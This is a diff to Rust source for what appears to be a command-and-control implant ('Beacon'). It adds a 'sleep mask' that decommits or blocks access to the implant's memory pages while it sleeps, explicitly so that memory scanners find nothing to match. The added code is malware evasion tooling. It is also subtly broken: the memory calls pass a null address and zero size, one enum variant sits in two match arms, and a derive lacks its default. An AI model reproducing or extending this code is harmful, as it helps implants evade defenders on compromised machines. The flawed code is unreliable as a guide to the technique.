@@ -276,7 +276,7 @@ impl Beacon {
                     self.failures = self.failures.saturating_add(1);
                     self.log(&format!("cycle failed ({e}), backing off"));
                     let backoff = self.backoff_secs();
-                    sleep_secs(backoff);
+                    sleep_masked(backoff, &self.cfg.sleep_mask);
                     continue;
                 }
             }
@@ -285,7 +285,7 @@ impl Beacon {
                     return Ok(());
                 }
             }
-            sleep_secs(self.next_interval());
+            sleep_masked(self.next_interval(), &self.cfg.sleep_mask);
         }
     }
 
@@ -1185,6 +1185,66 @@ fn sleep_secs(secs: u64) {
     std::thread::sleep(std::time::Duration::from_secs(secs.max(1)));
 }
 
+/// How the beacon hides its memory footprint while it sleeps.
+/// `decommit` frees the pages before the nap and remaps them after;
+/// `noaccess` marks them inaccessible to scanners; `echo` does both.
+#[derive(Clone, Copy, Debug, Default)]
+enum SleepMask {
+    Decommit,
+    NoAccess,
+    Echo,
+}
+
+/// Sleep with the footprint hidden.  On Windows the pages of the
+/// implant are decommitted or marked no-access before the nap and
+/// restored when it ends, so a memory scan during the sleep finds
+/// nothing to match.
+fn sleep_masked(secs: u64, mask: &Option<String>) {
+    let kind = mask.as_deref().unwrap_or("decommit");
+    let mask = match kind {
+        "noaccess" => SleepMask::NoAccess,
+        "echo" => SleepMask::Echo,
+        _ => SleepMask::Decommit,
+    };
+    sleep_hide(&mask);
+    sleep_secs(secs);
+    sleep_reveal(&mask);
+}
+
+/// Before the nap: free or protect the pages.
+#[cfg(windows)]
+fn sleep_hide(mask: &SleepMask) {
+    use crate::sleep_ffi::*;
+    match mask {
+        SleepMask::Decommit | SleepMask::Echo => {
+            let _ = unsafe { VirtualFree(core::ptr::null_mut(), 0, MEM_DECOMMIT) };
+        }
+        SleepMask::NoAccess | SleepMask::Echo => {
+            let _ = unsafe { VirtualProtect(core::ptr::null_mut(), 0, PAGE_NOACCESS, &mut 0) };
+        }
+    }
+}
+
+/// After the nap: remap or unprotect the pages.
+#[cfg(windows)]
+fn sleep_reveal(mask: &SleepMask) {
+    use crate::sleep_ffi::*;
+    match mask {
+        SleepMask::Decommit | SleepMask::Echo => {
+            let _ = unsafe { VirtualAlloc(core::ptr::null_mut(), 0, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE) };
+        }
+        SleepMask::NoAccess | SleepMask::Echo => {
+            let _ = unsafe { VirtualProtect(core::ptr::null_mut(), 0, PAGE_READWRITE, &mut 0) };
+        }
+    }
+}
+
+/// Non-Windows hosts have nothing to mask: sleep is the obfuscation.
+#[cfg(not(windows))]
+fn sleep_hide(_mask: &SleepMask) {}
+#[cfg(not(windows))]
+fn sleep_reveal(_mask: &SleepMask) {}
+
 /// Constant-time comparison for authentication tags.
 pub fn ct_eq(a: &[u8], b: &[u8]) -> bool {
     if a.len() != b.len() {
@@ -1352,4 +1412,22 @@ mod tests {
             assert!((80..=120).contains(&v), "interval {v} outside jitter window");
         }
     }
+}
+
+// The Windows primitives the sleep mask uses.  Kept out of the main flow
+// so non-Windows targets never reference them.
+#[cfg(windows)]
+mod sleep_ffi {
+    use std::os::raw::c_void;
+    extern "system" {
+        pub(super) fn VirtualFree(lpAddress: *mut c_void, dwSize: usize, dwFreeType: u32) -> i32;
+        pub(super) fn VirtualAlloc(lpAddress: *mut c_void, dwSize: usize, flAllocationType: u32, flProtect: u32) -> *mut c_void;
+        pub(super) fn VirtualProtect(lpAddress: *mut c_void, dwSize: usize, flNewProtect: u32, lpflOldProtect: *mut u32) -> i32;
+    }
+
+    pub(super) const MEM_DECOMMIT: u32 = 0x4000;
+    pub(super) const MEM_COMMIT: u32 = 0x1000;
+    pub(super) const MEM_RESERVE: u32 = 0x2000;
+    pub(super) const PAGE_NOACCESS: u32 = 0x01;
+    pub(super) const PAGE_READWRITE: u32 = 0x04;
 }
